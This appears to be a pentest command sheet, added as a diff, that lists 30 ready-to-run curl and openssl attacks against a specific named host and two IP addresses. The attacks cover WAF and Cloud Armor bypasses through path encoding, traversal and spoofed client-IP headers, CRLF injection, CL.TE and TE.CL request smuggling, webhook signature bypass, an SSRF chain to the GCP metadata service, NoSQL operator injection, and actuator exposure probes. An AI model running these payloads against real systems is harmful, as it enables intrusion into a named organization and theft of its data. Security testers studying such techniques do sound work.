@@ -1,0 +1,231 @@
+====================================================================
+30 TOP-NOTCH ADVANCED RED TEAM COMMANDS — GCP LB & CLOUD ARMOR
+Scope:
+  IP East:    34.182.242.181
+  IP Central: 136.119.237.234
+  Base Host:  uat-gcp-backend.humana.com
+  Paths:      /health, /webhook, /IVR/cxas-ocs-ivr-cr
+Directory:    pentest/
+====================================================================
+
+mkdir -p pentest
+
+
+====================================================================
+SECTION A: GCP LOAD BALANCER & CLOUD ARMOR EDGE BYPASS (1-12)
+====================================================================
+
+# 01. Direct East IP HTTPS with valid SNI + Host (Baseline Cloud Armor 403 check)
+curl -sk -i --resolve uat-gcp-backend.humana.com:443:34.182.242.181 "https://uat-gcp-backend.humana.com/health" | tee pentest/a01_east_baseline_health.txt
+# EXPECTED (Protected): 403 Forbidden (Cloud Armor block) ya GFE default 404.
+# NOT EXPECTED (Vuln): 200 OK with health JSON, DB details, env vars, version strings.
+
+# 02. Direct Central IP HTTPS with valid SNI + Host (Baseline)
+curl -sk -i --resolve uat-gcp-backend.humana.com:443:136.119.237.234 "https://uat-gcp-backend.humana.com/health" | tee pentest/a02_central_baseline_health.txt
+# EXPECTED (Protected): 403 / 404.
+# NOT EXPECTED (Vuln): 200 OK backend response.
+
+# 03. Path Confusion via Semicolon Matrix Param (--path-as-is) on East IP
+curl -sk --path-as-is -i --resolve uat-gcp-backend.humana.com:443:34.182.242.181 "https://uat-gcp-backend.humana.com/health/..;/webhook" | tee pentest/a03_semicolon_bypass.txt
+# EXPECTED (Protected): 403 / 404 (GFE normalizes and blocks).
+# NOT EXPECTED (Vuln): 200 / 400 / 405 backend response — Cloud Armor path rule bypass.
+
+# 04. Double URL-Encoded Slash Bypass (%252f) on IVR route
+curl -sk --path-as-is -i --resolve uat-gcp-backend.humana.com:443:34.182.242.181 "https://uat-gcp-backend.humana.com/IVR%252fcxas-ocs-ivr-cr" | tee pentest/a04_double_encoded_ivr.txt
+# EXPECTED (Protected): 403 / 404.
+# NOT EXPECTED (Vuln): 200 / 401 app response — URL decoding mismatch between Cloud Armor and GFE.
+
+# 05. Trailing Dot & Encoded Dot Exact-Match Bypass on /health
+curl -sk --path-as-is -i --resolve uat-gcp-backend.humana.com:443:34.182.242.181 "https://uat-gcp-backend.humana.com/health." | tee pentest/a05_trailing_dot.txt
+curl -sk --path-as-is -i --resolve uat-gcp-backend.humana.com:443:34.182.242.181 "https://uat-gcp-backend.humana.com/health%2e" | tee -a pentest/a05_trailing_dot.txt
+# EXPECTED (Protected): 403 / 404.
+# NOT EXPECTED (Vuln): 200 OK — Cloud Armor exact-match rule bypass via FQDN trailing dot.
+
+# 06. Unicode / Overlong UTF-8 Path Normalization Traversal on IVR
+curl -sk --path-as-is -i --resolve uat-gcp-backend.humana.com:443:34.182.242.181 "https://uat-gcp-backend.humana.com/IVR/cxas-ocs-ivr-cr/..%c0%afhealth" | tee pentest/a06_unicode_traversal.txt
+# EXPECTED (Protected): 400 / 403 / 404.
+# NOT EXPECTED (Vuln): 200 health data — overlong UTF-8 normalization bypass.
+
+# 07. Host Header @-Confusion (Userinfo Parsing Bypass in LB)
+curl -sk --path-as-is -i --resolve uat-gcp-backend.humana.com:443:34.182.242.181 "https://uat-gcp-backend.humana.com/" \
+  -H "Host: uat-gcp-backend.humana.com@127.0.0.1" | tee pentest/a07_host_at_confusion.txt
+# EXPECTED (Protected): 400 / 403 / 404.
+# NOT EXPECTED (Vuln): 200 internal page — parser confusion on userinfo@host.
+
+# 08. Trusted IP Header Spoofing (XFF, X-Real-IP, True-Client-IP, Akamai-Client-IP)
+curl -skI --resolve uat-gcp-backend.humana.com:443:34.182.242.181 "https://uat-gcp-backend.humana.com/health" \
+  -H "X-Forwarded-For: 127.0.0.1" \
+  -H "X-Real-IP: 127.0.0.1" \
+  -H "True-Client-IP: 127.0.0.1" \
+  -H "Akamai-Client-IP: 127.0.0.1" | tee pentest/a08_trusted_ip_spoof.txt
+# EXPECTED (Protected): 403 (Cloud Armor IP layer check; headers ignored).
+# NOT EXPECTED (Vuln): 200 OK — Cloud Armor whitelist trusting client-supplied IP headers.
+
+# 09. Multi-Value XFF & CRLF Injection to Confuse Cloud Armor IP Parser
+curl -skI --resolve uat-gcp-backend.humana.com:443:34.182.242.181 "https://uat-gcp-backend.humana.com/health" \
+  -H $'X-Forwarded-For: 127.0.0.1, 34.182.242.181\r\nX-Forwarded-For: 127.0.0.1' | tee pentest/a09_xff_crlf_multivalue.txt
+# EXPECTED (Protected): 403 / 400 malformed header rejection.
+# NOT EXPECTED (Vuln): 200 OK — first/last IP parsing mismatch in Cloud Armor rule.
+
+# 10. Google Internal Health-Check UA & Trace Header Spoofing
+curl -skI --resolve uat-gcp-backend.humana.com:443:34.182.242.181 "https://uat-gcp-backend.humana.com/health" \
+  -H "User-Agent: GoogleHC/1.0" \
+  -H "X-Goog-Internal: true" \
+  -H "X-Cloud-Trace-Context: 0" | tee pentest/a10_googlehc_spoof.txt
+# EXPECTED (Protected): 403 (no implicit trust on Google internal UAs/headers).
+# NOT EXPECTED (Vuln): 200 OK health details — internal health-check spoof accepted.
+
+# 11. HTTP/2 Pseudo-Header Override Smuggling (:path / :method)
+curl -sk -i --http2 --resolve uat-gcp-backend.humana.com:443:34.182.242.181 "https://uat-gcp-backend.humana.com/health" \
+  -H ":path: /IVR/cxas-ocs-ivr-cr" \
+  -H ":method: GET" | tee pentest/a11_h2_pseudo_override.txt
+# EXPECTED (Protected): 400 / 403 (GFE rejects pseudo-header override).
+# NOT EXPECTED (Vuln): 200 IVR response — HTTP/2 pseudo-header routing confusion.
+
+# 12. h2c (HTTP/2 Cleartext) Upgrade Smuggling Probe
+curl -sk -i --http2-prior-knowledge --resolve uat-gcp-backend.humana.com:443:34.182.242.181 "https://uat-gcp-backend.humana.com/health" \
+  -H "Upgrade: h2c" -H "Connection: Upgrade, HTTP2-Settings" | tee pentest/a12_h2c_upgrade.txt
+# EXPECTED (Protected): 403 / protocol error / connection closed.
+# NOT EXPECTED (Vuln): 200 OK backend response — h2c upgrade mishandling at GFE.
+
+
+====================================================================
+SECTION B: HTTP SMUGGLING, DESYNC & PARSER DIFFERENTIAL (13-18)
+====================================================================
+
+# 13. CL.TE Request Smuggling Probe
+curl -sk -i --resolve uat-gcp-backend.humana.com:443:34.182.242.181 "https://uat-gcp-backend.humana.com/health" \
+  -H "Content-Length: 13" -H "Transfer-Encoding: chunked" \
+  -d $'0\r\n\r\nGET /webhook HTTP/1.1\r\nHost: uat-gcp-backend.humana.com\r\n\r\n' | tee pentest/a13_clte_smuggling.txt
+# EXPECTED (Protected): 400 Bad Request / 403 / connection closed by GFE.
+# NOT EXPECTED (Vuln): Timeout, 200 OK, ya merged second response — CL.TE desync.
+
+# 14. TE.CL Request Smuggling Probe
+curl -sk -i --resolve uat-gcp-backend.humana.com:443:34.182.242.181 "https://uat-gcp-backend.humana.com/health" \
+  -H "Content-Length: 4" -H "Transfer-Encoding: chunked" \
+  -d $'5c\r\nGET /webhook HTTP/1.1\r\nHost: uat-gcp-backend.humana.com\r\nContent-Length: 15\r\n\r\nx=1\r\n0\r\n\r\n' | tee pentest/a14_tecl_smuggling.txt
+# EXPECTED (Protected): 400 / 403 / connection reset.
+# NOT EXPECTED (Vuln): 200 / backend response — TE.CL desync possible.
+
+# 15. Oversized Header WAF Engine Limit Bypass (16KB X-Pad)
+python3 -c "print('GET /health HTTP/1.1\r\nHost: uat-gcp-backend.humana.com\r\nX-Pad: ' + 'A'*16384 + '\r\nConnection: close\r\n\r\n')" | openssl s_client -quiet -connect 34.182.242.181:443 -servername uat-gcp-backend.humana.com 2>/dev/null | tee pentest/a15_oversized_header.txt
+# EXPECTED (Protected): 400 / 431 / 403 / connection reset by GFE.
+# NOT EXPECTED (Vuln): 200 OK — header-size limit bypass where WAF skips inspection.
+
+# 16. HTTP/1.0 Downgrade & Chunked Body Mismatch
+curl -skI --http1.0 --resolve uat-gcp-backend.humana.com:443:34.182.242.181 "https://uat-gcp-backend.humana.com/health" \
+  -H "Transfer-Encoding: chunked" | tee pentest/a16_http10_downgrade.txt
+# EXPECTED (Protected): 403 / 400.
+# NOT EXPECTED (Vuln): 200 OK — protocol downgrade bypassing Cloud Armor.
+
+# 17. Backend Service Timing & Size Differential across Paths
+for p in /health /webhook /IVR/cxas-ocs-ivr-cr /nonexistent-xyz; do
+  echo -n "$p : "
+  curl -sk -o /dev/null -w "%{http_code} time=%{time_total} size=%{size_download}\n" --resolve uat-gcp-backend.humana.com:443:34.182.242.181 "https://uat-gcp-backend.humana.com$p"
+done | tee pentest/a17_timing_diff.txt
+# EXPECTED (Protected): Consistent 403 timing/size across all paths.
+# NOT EXPECTED (Vuln): Clear timing/status/size difference — indicates route reached backend/Cloud Armor differential.
+
+# 18. HTTP Method Tunneling via _method & X-HTTP-Method-Override on IVR
+curl -skI --resolve uat-gcp-backend.humana.com:443:34.182.242.181 -X POST \
+  "https://uat-gcp-backend.humana.com/IVR/cxas-ocs-ivr-cr?_method=GET" \
+  -H "X-HTTP-Method-Override: GET" | tee pentest/a18_verb_tunneling.txt
+# EXPECTED (Protected): 403 / 405.
+# NOT EXPECTED (Vuln): 200 backend response — method override honored downstream.
+
+
+====================================================================
+SECTION C: WEBHOOK & IVR APPLICATION-LAYER ATTACKS (19-26)
+====================================================================
+
+# 19. Webhook Signature Bypass — Content-Type Switch + Zeroed HMAC
+curl -sk -i --resolve uat-gcp-backend.humana.com:443:34.182.242.181 -X POST "https://uat-gcp-backend.humana.com/webhook" \
+  -H "Content-Type: text/plain" \
+  -H "X-Hub-Signature-256: sha256=0000000000000000000000000000000000000000000000000000000000000000" \
+  -d '{}' | tee pentest/a19_webhook_sig_ct_bypass.txt
+# EXPECTED (Protected): 403 Cloud Armor / 401 app signature reject.
+# NOT EXPECTED (Vuln): 200 / 202 — signature check skipped on text/plain or dummy hash.
+
+# 20. Webhook Multipart Boundary Confusion (WAF Body Inspection Bypass)
+curl -sk -i --resolve uat-gcp-backend.humana.com:443:34.182.242.181 -X POST "https://uat-gcp-backend.humana.com/webhook" \
+  -H "Content-Type: multipart/form-data; boundary=--x" \
+  --data-binary $'----x\r\nContent-Disposition: form-data; name="a"\r\n\r\n1\r\n----x--' | tee pentest/a20_multipart_boundary.txt
+# EXPECTED (Protected): 403 / 400.
+# NOT EXPECTED (Vuln): 200 / 500 — body parsed by backend skipping WAF.
+
+# 21. Webhook Replay / Old Timestamp with Dummy Payload
+curl -sk -i --resolve uat-gcp-backend.humana.com:443:34.182.242.181 -X POST "https://uat-gcp-backend.humana.com/webhook" \
+  -H "Content-Type: application/json" \
+  -H "X-Timestamp: 1700000000" \
+  -d '{"event":"ping","id":"1"}' | tee pentest/a21_webhook_replay.txt
+# EXPECTED (Protected): 403 / 401.
+# NOT EXPECTED (Vuln): 200 OK — timestamp/replay validation missing.
+
+# 22. Webhook Host Header Injection + SSRF Chain to GCP Metadata
+curl -sk -i --resolve uat-gcp-backend.humana.com:443:34.182.242.181 -X POST "https://uat-gcp-backend.humana.com/webhook" \
+  -H "Host: metadata.google.internal" \
+  -H "Content-Type: application/json" \
+  -d '{"url":"http://metadata.google.internal/computeMetadata/v1/","headers":{"Metadata-Flavor":"Google"}}' | tee pentest/a22_host_ssrf_chain.txt
+# EXPECTED (Protected): 403 / 400.
+# NOT EXPECTED (Vuln): 200 + GCP metadata JSON — SSRF/Host confusion critical.
+
+# 23. IVR NoSQL / Parameter Pollution Injection
+curl -sk -i --resolve uat-gcp-backend.humana.com:443:34.182.242.181 "https://uat-gcp-backend.humana.com/IVR/cxas-ocs-ivr-cr?caller[\$ne]=1&ani[\$gt]=0" | tee pentest/a23_ivr_nosqli.txt
+# EXPECTED (Protected): 403 / 401 / 400.
+# NOT EXPECTED (Vuln): 200 with data or DB error — operator injection.
+
+# 24. IVR Unauthenticated GET + Hidden Verb/Method Enumeration
+for m in GET POST PUT DELETE PATCH OPTIONS; do
+  echo -n "$m: "
+  curl -sk -X $m -o /dev/null -w "%{http_code} %{size_download}\n" --resolve uat-gcp-backend.humana.com:443:34.182.242.181 "https://uat-gcp-backend.humana.com/IVR/cxas-ocs-ivr-cr"
+done | tee pentest/a24_ivr_method_enum.txt
+# EXPECTED (Protected): Sab 403 / 405.
+# NOT EXPECTED (Vuln): Koi 200/500 response — unauthenticated method accepted.
+
+# 25. Header URL-Rewrite Bypass (X-Original-URL / X-Rewrite-URL / X-Forwarded-Prefix)
+for h in "X-Original-URL: /health" "X-Rewrite-URL: /health" "X-Forwarded-Prefix: /health" "X-Forwarded-Host: localhost"; do
+  echo "=== $h ==="
+  curl -skI --resolve uat-gcp-backend.humana.com:443:34.182.242.181 "https://uat-gcp-backend.humana.com/" -H "$h"
+done | tee pentest/a25_header_url_rewrite.txt
+# EXPECTED (Protected): 403 / 404 across all.
+# NOT EXPECTED (Vuln): 200 OK / 500 backend error — rewrite honored by LB.
+
+# 26. Admin/Debug/Actuator Exposure on all 3 paths via Header Rewrite + Traversal
+for p in "/health/../actuator/env" "/webhook/../actuator/metrics" "/IVR/cxas-ocs-ivr-cr/../actuator/heapdump" "/health%00" "/webhook%20" "/IVR/cxas-ocs-ivr-cr%3f"; do
+  echo -n "$p : "
+  curl -sk --path-as-is -o /dev/null -w "%{http_code} %{size_download}\n" --resolve uat-gcp-backend.humana.com:443:34.182.242.181 "https://uat-gcp-backend.humana.com$p"
+done | tee pentest/a26_actuator_traversal.txt
+# EXPECTED (Protected): Sab 400 / 403 / 404.
+# NOT EXPECTED (Vuln): 200 with env/heapdump/metrics data — actuator exposure via traversal.
+
+
+====================================================================
+SECTION D: TLS, CACHE, DNS & EVIDENCE CONSOLIDATION (27-30)
+====================================================================
+
+# 27. Direct IP TLS Cert & SAN Leak Check (Both IPs)
+echo | openssl s_client -connect 34.182.242.181:443 2>/dev/null | openssl x509 -noout -subject -issuer -dates -ext subjectAltName | tee pentest/a27_east_cert.txt
+echo | openssl s_client -connect 136.119.237.234:443 2>/dev/null | openssl x509 -noout -subject -issuer -dates -ext subjectAltName | tee pentest/a27_central_cert.txt
+# EXPECTED (Protected/Info): GCP default cert (*.googleusercontent.com / Google Trust Services) ya valid humana UAT cert. Benign info leak only.
+# NOT EXPECTED (Vuln): Wildcard/internal SAN leak (*.humana.internal, *.corp.humana.com) — Medium info disclosure.
+
+# 28. Cache Poisoning / Akamai-GCP Forwarding Header Probe
+curl -skI --resolve uat-gcp-backend.humana.com:443:34.182.242.181 "https://uat-gcp-backend.humana.com/health" \
+  -H "X-Cache-Key: /health" \
+  -H "Pragma: akamai-x-cache-on" \
+  -H "X-Check-Cacheable: YES" | tee pentest/a28_cache_poison_headers.txt
+# EXPECTED (Protected): 403 with no cache hit headers.
+# NOT EXPECTED (Vuln): X-Cache: Hit / Age / debug cache headers — caching misconfig.
+
+# 29. DNS / CNAME / WHOIS Origin Leak Verification
+dig uat-gcp-backend.humana.com A +short > pentest/a29_dns_whois.txt
+dig uat-gcp-backend.humana.com CNAME +short >> pentest/a29_dns_whois.txt
+whois 34.182.242.181 | grep -iE "orgname|netname|country" >> pentest/a29_dns_whois.txt
+whois 136.119.237.234 | grep -iE "orgname|netname|country" >> pentest/a29_dns_whois.txt
+# EXPECTED (Protected): A record Akamai edge par resolve ho; WHOIS Google LLC for LB IPs.
+# NOT EXPECTED (Vuln): A record directly 34.182.242.181 / 136.119.237.234 par — Akamai/WAF bypass (HIGH).
+
+# 30. Final Consolidated Advanced Evidence Report
+cat pentest/a01_*.txt pentest/a02_*.txt pentest/a03_*.txt pentest/a04_*.txt pentest/a05_*.txt pentest/a06_*.txt pentest/a07_*.txt pentest/a08_*.txt pentest/a09_*.txt pentest/a10_*.txt pentest/a11_*.txt pentest/a12_*.txt pentest/a13_*.txt pentest/a14_*.txt pentest/a15_*.txt pentest/a16_*.txt pentest/a17_*.txt pentest/a18_*.txt pentest/a19_*.txt pentest/a20_*.txt pentest/a21_*.txt pentest/a22_*.txt pentest/a23_*.txt pentest/a24_*.txt pentest/a25_*.txt pentest/a26_*.txt pentest/a27_*.txt pentest/a28_*.txt pentest/a29_*.txt > pentest/FINAL_ADVANCED_REDTEAM_REPORT.txt
+# EXPECTED: Consolidated report ready for Soumalya.
+# NOT EXPECTED: N/A.
